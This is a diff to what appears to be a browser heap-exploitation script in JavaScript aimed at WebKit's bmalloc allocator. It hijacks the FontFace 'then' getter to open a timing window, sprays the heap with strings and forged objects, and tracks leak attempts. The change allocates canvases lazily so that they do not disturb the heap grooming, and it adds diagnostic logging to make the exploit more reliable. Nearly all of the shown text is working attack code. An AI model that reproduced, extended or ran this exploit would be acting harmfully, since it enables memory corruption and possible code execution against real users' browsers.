@@ -63,6 +63,23 @@ let fr_handoff = null;
 let fr_leak_try = 0;
 let fr_fam1 = 'FR1';
 
+// Stage 1 grooms the native (bmalloc) heap, and a canvas + 2D context is a
+// native allocation. Upstream fr_prepare() builds all FR_MAX_CYCLES of them
+// before the spray; only the cycle actually reached needs its slot, so grow
+// on demand instead. Must be called BEFORE document.fonts.add(), never from
+// inside the `then` getter, which is the critical window.
+function fr_ensure(i) {
+  if (fr_ctx[i]) return;
+  const c = document.createElement('canvas');
+  c.width = c.height = 10;
+  c.id = 'frc' + (i + 1);
+  c.style.display = 'none';
+  document.body.appendChild(c);
+  fr_ctx[i] = c.getContext('2d');
+  if (!fr_keep[i]) fr_keep[i] = [];
+  if (!fr_spray[i]) fr_spray[i] = [];
+}
+
 function fr_u32(s, o) {
   return (s.charCodeAt(o) | (s.charCodeAt(o + 1) << 8) | (s.charCodeAt(o + 2) << 16) | (s.charCodeAt(o + 3) << 24)) >>> 0;
 }
@@ -171,6 +188,7 @@ function fr_sync_cycle(d) {
   fr_stage++;
   const s = fr_stage;
   fr_plan[s] = d;
+  fr_ensure(s - 1);
   const ur = 'U+' + d.from.toString(16).toUpperCase() + '-' + d.to.toString(16).toUpperCase();
   const face = new FontFace('FR' + s, 'local(serif)', { unicodeRange: ur });
   if (s === 5) fr_face5 = face;
@@ -665,16 +683,9 @@ function fr_init_stage_one() {
 }
 
 function fr_prepare() {
-  for (let i = 0; i < FR_MAX_CYCLES; i++) {
-    const c = document.createElement('canvas');
-    c.width = c.height = 10;
-    c.id = 'frc' + (i + 1);
-    c.style.display = 'none';
-    document.body.appendChild(c);
-    fr_ctx.push(c.getContext('2d'));
-    fr_keep.push([]);
-    fr_spray.push([]);
-  }
+  // Stage 1 uses slot 0, stage 2 uses slot 1; later cycles allocate themselves.
+  fr_ensure(0);
+  fr_ensure(1);
   while (font_sets.length < 3) font_sets.push(new FontFaceSet([]));
 
   Object.defineProperty(FontFace.prototype, 'then', {
@@ -688,7 +699,8 @@ function fr_prepare() {
         if (s === 1) {
           fr_inner_sizes(fr_fam1, fr_keep[0], 'S1', 'a');
           for (let i = 0; i < 400; i++) fr_spray[0].push(String.fromCharCode(0).repeat(824));
-          fr_log('S1-SPRAY', 'try=' + fr_leak_try + '|fam=' + fr_fam1 + '|strings=' + fr_spray[0].length);
+          fr_log('S1-SPRAY', 'try=' + fr_leak_try + '|fam=' + fr_fam1 + '|strings=' + fr_spray[0].length +
+            '|canvases=' + fr_ctx.length + '|faces=' + document.fonts.size + '|domnodes=' + document.body.childElementCount);
         } else if (s === 2) {
           fr_inner_sizes('FR2', fr_keep[1], 'S2', 'a');
           fr_make_forge_spray(fr_s_alloc_lo, fr_s_alloc_hi, 400, fr_spray[1]);
